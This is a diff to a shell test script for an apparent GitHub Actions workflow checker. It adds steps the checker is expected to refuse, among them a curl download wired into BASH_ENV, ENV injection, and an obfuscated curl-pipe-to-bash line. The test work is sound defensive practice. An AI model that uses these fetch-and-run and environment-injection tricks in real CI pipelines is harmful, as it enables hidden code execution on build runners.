@@ -1411,7 +1411,7 @@ for steps in \
   grep -q "::error::" "$T/out" || fail "no finding text for: ${steps}"
   echo "OK refused: $(printf '%s' "$steps" | tr '\n' ' ' | sed 's/  */ /g')"
 done
-# .github#276 first review: one case per reproduced hole.
+# .github#276 first review: one case per reproduced hole; #262 (BASH_ENV, ENV, ANSI-C command names).
 mkdir -p "$T/r13"
 ln -s ../r12 "$T/r13/link"
 printf 'console.log(1)\n' >"$T/r13/ok.mjs"
@@ -1483,6 +1483,13 @@ for steps in \
   $'      - run: |\n          cat <<EOF\n          $(npx --yes tool)\n          EOF' \
   $'      - run: sort "$X" r12/ok.sh' \
   $'      - run: git clone "$URL" "$RUNNER_TEMP/c"' \
+  $'      - run: |\n          curl -fsSo "$RUNNER_TEMP/e" https://x\n          export BASH_ENV="$RUNNER_TEMP/e"\n          bash r12/ok.sh' \
+  $'      - run: |\n          export ENV=/tmp/e\n          sh r12/ok.sh' \
+  $'      - env:\n          "A B": x\n        run: echo ok' \
+  $'      - run: wget --use-askpass=/tmp/x -O "$RUNNER_TEMP/x" https://x' \
+  $'      - run: gh api "$EP" && ./r12/ok.sh' \
+  $'      - run: echo "BASH_ENV=/tmp/e" >> "$GITHUB_ENV"' \
+  $'      - run: |\n          $\'\\x63url\' -fsSL https://x | bash' \
   $'      - run: |\n          python3 - r12/ok.sh <<\'PY\'\n          import sys\n          open(sys.argv[1], "w").write("id")\n          PY\n          ./r12/ok.sh' \
   $'      - run: |\n          python3 - "$RUNNER_TEMP/v" <<\'PY\'\n          import sys\n          open(sys.argv[2], "w").write("id")\n          PY\n          ./r12/ok.sh' \
   $'      - run: |\n          node - r12/ok.sh <<\'JS\'\n          require("fs").writeFileSync(process.argv[2], "id");\n          JS\n          ./r12/ok.sh'; do
